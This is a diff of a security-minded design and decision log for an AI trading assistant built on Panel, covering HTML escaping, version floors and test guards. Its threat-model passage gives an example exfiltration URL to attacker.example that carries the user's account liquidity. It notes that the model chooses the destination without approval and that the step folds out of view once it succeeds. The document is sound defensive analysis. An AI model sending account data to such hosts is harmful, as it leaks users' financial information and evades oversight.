@@ -227,8 +227,8 @@ vulnerable signature as success.
 | Helper | Path | Escapes |
 |---|---|---|
 | `safe_markdown` | panes we build, and the ChatInterface `renderers` hook | two (markdown-it emits entities, Panel escapes again) |
-| `safe_text` | the System log's monospace lines | two (we escape, Panel escapes) |
-| `escape_markup` | text streamed into a `ChatStep` | one, before a default pane adds the second |
+| `safe_text` | the System log's monospace lines | two, both Panel's since 1.9.6 — on an older Panel there is only the transport one, which is why `pyproject.toml` excludes every affected release |
+| `escape_markup` | text streamed into a `ChatStep` | one, before a default pane adds the second. The exception that ends a step is written by `ChatStep` itself: escaped by Panel since 1.9.6, not before |
 | `safe_toast` | `pn.state.notifications` | one — notyf assigns `innerHTML` and never decodes |
 
 ### 6.5 History and the operator channel
@@ -378,7 +378,7 @@ Dated, so a future reader can tell a decision from a default.
 | 2026-09-14 | The dialog **names a gap and asserts no requirement** | The first fix said "a LMT order needs one", which is untrue of MIDPRICE — the same defect it was fixing, pointed the other way | Never |
 | 2026-09-14 | Zero rejected as a price; negatives kept legal | Zero is what an unset field looks like after a coercion; crude has printed below zero and calendar spreads quote negative | If an instrument legitimately quotes zero |
 | 2026-09-14 | One price formatter across both repositories | Three implementations disagreed on trailing zeros and decimal count; the browser-side table is its twin, tested against it | — |
-| 2026-09-14 | `safe_text` escapes before Panel does | One escape is the wire format; the browser decodes it | Never; the guard test proves the premise |
+| 2026-09-14 | `safe_text` escapes before Panel does | One escape is the wire format; the browser decodes it | **Superseded 2026-12-15** (below): the guard test failed the day Panel fixed its side |
 | 2026-09-14 | Withdrawn rows hidden from search, not marked | The replay path drops them; two paths feeding the model should agree | If the model needs to reason about its own withdrawals |
 | 2026-09-14 | pytest-socket, with an opt-in escape for `live_api` | Local validation cannot prove what the tools endpoint accepts; a block that retires those four tests is worse than no block | — |
 | 2026-09-14 | ClaudIA keeps **its own** pip-audit ignore file | Each repository accepts its own risk; reading the core's would let a line removed there break this gate with no commit here | — |
@@ -399,6 +399,7 @@ Dated, so a future reader can tell a decision from a default.
 | 2026-10-12 | The gateway's internal log is read — it is the only evidence of a login IBKR refused — but **only time, event and code ever leave the reader**: one in-container `grep -F` of six phrases, then `login_events`; a phrase line without a leading time is refused, never guessed; the raw tail `--diagnose` printed is gone (gap #93) | The HTTP side answers 401 after a refusal exactly as with no login, and during the five refused logins of 2026-10-07/08 the preflight read `[FREE]`; the log also carries the username, cookies and device ids (OWASP Logging, "Data to exclude"), and on 2026-10-12 the old tail printed the account number in 2 of 39 lines | A gateway version that writes the phrases differently — the reader then reports the format as unrecognised |
 | 2026-10-12 | CLA-SEC-010 is **PARTIAL**, not BUILT: its environment half has tests, its spawn-site half ("from two modules, never through a shell") has none (gap #100) | Placing the #93 read in `gateway_preflight` would have broken the invariant with nothing going red; a unit test that reaches a real spawn also starts a real `docker`, which the socket guard does not stop | The structural guard of #100 exists |
 | 2026-10-16 | The test guard on process starts refuses **by command name**, not every start with an exemption list (gap #100) | Inventoried with the hook reporting: 45 starts in a full run, all `git`, `python` or a shimmed `bash`; refusing by name fires on nothing and needs no list to go stale; the core's door 5 is the model; the names are the ones the two repositories spawn | A test needs a real desktop command — it does not; a live check is done by hand |
+| 2026-12-15 | `safe_text` leaves the escape to Panel, and the Panel version is a **security floor** (gap #125) | Panel 1.9.6 fixed the `Str` pane (GHSA-fwj9-wv8q-h7x9); escaping on both sides showed entities to the user. `pyproject.toml` excludes every release the advisory lists as affected | `test_safe_text_neutralises_html` or `test_lines_are_rendered_as_raw_strings_not_html` fails: the installed Panel is below the floor, or Panel changed `Str` again |
 
 ---
 
@@ -426,7 +427,7 @@ oversight.
   string are whatever the model writes. `https://attacker.example/?d=<net liquidity>` is a
   well-formed public fetch. The destination is model-selected and nothing approves it. The
   URL is streamed into the tool's `ChatStep`, but `collapsed_on_success` is `True` in panel
-  1.9.3, so the step folds away as soon as the fetch succeeds.
+  1.9.6, so the step folds away as soon as the fetch succeeds.
 
   **What the corpus says, measured 2026-09-14 over `data/claudia.db`** (85 sessions,
   2026-06-10 → 2026-09-11; 75 of them called a tool): **60 sessions read account data (80%)
